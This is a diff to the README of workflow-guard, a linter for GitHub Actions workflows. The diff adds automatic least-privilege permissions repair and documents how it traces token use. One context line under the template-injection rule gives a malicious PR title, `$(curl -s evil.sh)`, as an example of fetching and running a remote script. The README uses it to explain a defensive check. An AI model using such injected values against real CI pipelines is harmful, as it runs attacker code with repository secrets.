@@ -40,8 +40,8 @@ finding.
 ### What each rule looks at
 
 - **WG001 unpinned-action.** `uses:` with a tag or branch (`@v4`, `@main`), a short SHA, or no version. A tag can be moved to malicious code after you've reviewed it; a full 40-character commit SHA can't. Covers steps and reusable workflows (`jobs.<id>.uses`).
-- **WG002 missing-permissions.** No `permissions:` at the top and at least one job without its own. The token then gets the repository's default, which may be read/write for everything.
-- **WG003 write-all.** `permissions: write-all` at workflow or job level.
+- **WG002 missing-permissions.** No `permissions:` at the top and at least one job without its own. The token then gets the repository's default, which may be read/write for everything. The finding says what each job needs, worked out from its steps (see [Which permissions a job needs](#which-permissions-a-job-needs)).
+- **WG003 write-all.** `permissions: write-all` at workflow or job level, with the same advice.
 - **WG004 template-injection.** `${{ github.event.pull_request.title }}` and other outsider-controlled values (issue/PR/comment text, branch names, commit messages) inside `run:`, `actions/github-script` or the script input of an action that runs one (see [Actions that run a script](#actions-that-run-a-script)). The value is pasted into the script before it runs, so a PR titled `$(curl -s evil.sh)` downloads and runs that script. Pass it through `env:` and use `"$TITLE"` instead. In a composite action or a reusable workflow (`on: workflow_call`), `${{ inputs.* }}` in `run:` is reported too (medium): the calling workflow may pass untrusted text. When the caller (a job or a step) is one of the checked files, what it really passes in `with:` decides instead (high for a PR title, nothing for clean values; see below). Detours are followed too: `env:`, `$GITHUB_ENV`, `$GITHUB_OUTPUT` and job outputs (see below).
 - **WG005 pull-request-target.** `pull_request_target` runs with secrets even for pull requests from forks. Checking out the PR's head (`ref: ${{ github.event.pull_request.head.sha }}`, or a `refs/pull/...` ref) then runs a stranger's code with those secrets. A step whose `if:` (or its job's, or a needed job's) is false for a fork's pull request isn't reported: `github.event.pull_request.head.repo.full_name == github.repository`, `!github.event.pull_request.head.repo.fork`, an allow-list of `github.event.pull_request.author_association`, `github.event_name == 'push'` in a workflow with more triggers (see How it works). The reminder goes when every job keeps forks out.
 - **WG006 persisted-credentials.** `actions/checkout` without `persist-credentials: false` leaves the token in `.git/config`, readable by every later step.
@@ -261,7 +261,7 @@ workflow-guard --write-baseline         # accept today's findings (see Baseline)
 workflow-guard --baseline FILE          # report only what isn't in FILE
 workflow-guard --explain WG004          # what a rule finds, an example and its fix (no id: the list)
 workflow-guard --list-rules
-workflow-guard --fix                    # repair WG001, WG004, WG006 and WG008 (rewrites the files)
+workflow-guard --fix                    # repair WG001-WG004, WG006 and WG008 (rewrites the files)
 workflow-guard --diff                   # show what --fix would change, write nothing
 ```
 
@@ -280,12 +280,13 @@ To accept a finding on one line, add a comment there:
 
 ### Repairing findings: `--fix`
 
-`workflow-guard --fix` repairs four of the rules in place; `--diff` prints the same changes and writes
+`workflow-guard --fix` repairs six of the rules in place; `--diff` prints the same changes and writes
 nothing (exit code 1 if there are any). `--ignore` leaves rules out: `--fix --ignore WG001` needs no network.
 
 | Rule | What `--fix` does |
 |------|-------------------|
 | WG001 | pins the action to the commit of its tag (see [Pinning](#pinning-actions-automatically)) |
+| WG002, WG003 | writes the `permissions:` each job needs (see [below](#which-permissions-a-job-needs)) |
 | WG004, WG008 | moves the `${{ }}` from the script to the step's `env:` and reads the variable |
 | WG006 | adds `persist-credentials: false` |
 
@@ -325,6 +326,49 @@ these changes, or nothing is written.
 
 Read the diff before you commit it. What a script of yours or an action does with a value isn't visible
 here, and in a private repository an action that fetches with the checkout's token needs that token.
+
+### Which permissions a job needs
+
+```diff
++permissions:
++  contents: read
++
+ jobs:
+   test:
+     ...
+   release:
+     runs-on: ubuntu-latest
++    permissions:
++      contents: write
+     steps:
+       - uses: softprops/action-gh-release@...
+```
+
+The `GITHUB_TOKEN` can reach code in four ways, and each shows in the workflow: an action's input (given, or by default), the
+`github` of `actions/github-script`, an `env:` or a `${{ }}` in a script, and the credentials `actions/checkout` leaves for git.
+workflow-guard follows them and looks up what is done with the token:
+
+- about 230 widely used actions in a table (`token_uses.py`), made from their `action.yml` files and READMEs;
+- `github.rest.issues.addLabels(...)`, `github.request('POST /repos/...')`, `gh api` and `curl` by GitHub's own table of
+  permissions per REST call (`api.py`, generated by `scripts/api_permissions.py`); other `gh` commands by a table;
+- `git push`, `npm publish`, `docker login ghcr.io`, steps that sign in with OIDC (`id-token: write`);
+- local actions, called workflows, scripts of `package.json` and files a github-script `require`s are read too.
+
+A token of your own (`token: ${{ secrets.PAT }}`) needs no permissions, so those calls don't count. Comments and labels take
+`issues` or `pull-requests`, whichever the workflow's events are about, and both when they don't say.
+
+With the token in reach, every command has to be a known one (`token_commands.py`), and may name the token only where it is looked at:
+in `gh`, `curl`, `git` or a login. With only git's credentials in reach, compilers, linters and test runners are trusted not to push;
+shell scripts and the scripts of `package.json` are read; and where any other program of the project runs (`make`, `python x.py`,
+`gradlew`), no file of the repository may push or name a tool that does, because what the program calls can't be seen.
+As soon as something isn't understood (an action not in the table, a GraphQL call, a program nobody listed), the finding names
+it with its line, and `--fix` leaves the file's permissions alone. It also adds none to a reusable workflow: one that asks for
+more than its caller allows doesn't start.
+
+On 654 public workflows, the jobs that already have `permissions:` were compared with what comes out here: of 750 jobs that are
+understood, 287 are the same. The other differences were read in part, all those that looked like something missed here: most
+are permissions their authors grant and nothing uses, or a workflow-level grant meant for another job. Still, **read the diff and watch the first run**: a missing permission fails
+with `Resource not accessible by integration`.
 
 ### Pinning actions automatically
 
@@ -685,6 +729,11 @@ src/workflow_guard/
   scripts.py   where a step's script text is: run:, github-script, actions that run an input
   config.py    .github/workflow-guard.yml: finding, reading and checking the settings file
   fix.py       --fix for WG001: GitHubResolver (API lookups), pin_actions (text edits), comment style
+  permissions.py  WG002/WG003: which permissions a job needs, followed through its steps
+  token_uses.py   what actions and gh commands do with the token
+  token_commands.py  what the commands of a script do with it
+  api.py       the permission of each REST call (generated by scripts/api_permissions.py)
+  grant.py     --fix for WG002 and WG003: the permissions written into the file
   repair.py    --fix for WG004, WG006, WG008: names, edits in the YAML text, checking the result
   quoting.py   where a ${{ }} stands in a bash script or a github-script, and how a variable goes there
   flow.py      whether a value in a bash variable can still run as code
@@ -696,6 +745,7 @@ src/workflow_guard/
   cli.py       arguments, file discovery, text/JSON/SARIF/GitHub output, exit codes
 action.yml     the composite GitHub Action
 scripts/release_check.py  the Release check workflow's script (versions, tags, releases, changelog)
+scripts/api_permissions.py  makes src/workflow_guard/api.py from GitHub's and Octokit's public files
 scripts/differential.py   random github-scripts run in Node (differential.js) and in jscript.py:
                where the two differ
 scripts/differential_fix.py  random bash and github-scripts run before and after --fix, with harmless
@@ -806,8 +856,9 @@ CHANGELOG.md.
   counts as no cache.
 - WG001 doesn't check that a SHA really belongs to the repository's tag (a SHA from a fork works
   on GitHub too).
-- `--fix` repairs WG001, WG004, WG006 and WG008. The other rules need a human decision (which
-  permissions a job needs). It reads bash the way it is usually written, not all of it, and looks at one
+- `--fix` repairs WG001 to WG004, WG006 and WG008. The other rules need a human decision. The permissions of a job are
+  only as good as the table of actions: a new version of one may need others, and what a program does with git's
+  credentials is judged by its name and by the text of its file: a compiler or a test runner is trusted not to push. It reads bash the way it is usually written, not all of it, and looks at one
   script at a time: a value written to a data file or passed to another program counts as text, whatever
   that program or a later step does with it. A list of the actions that need the checkout's token can't be complete.
 - The SARIF output isn't checked against the JSON schema in CI (it was checked by hand, see
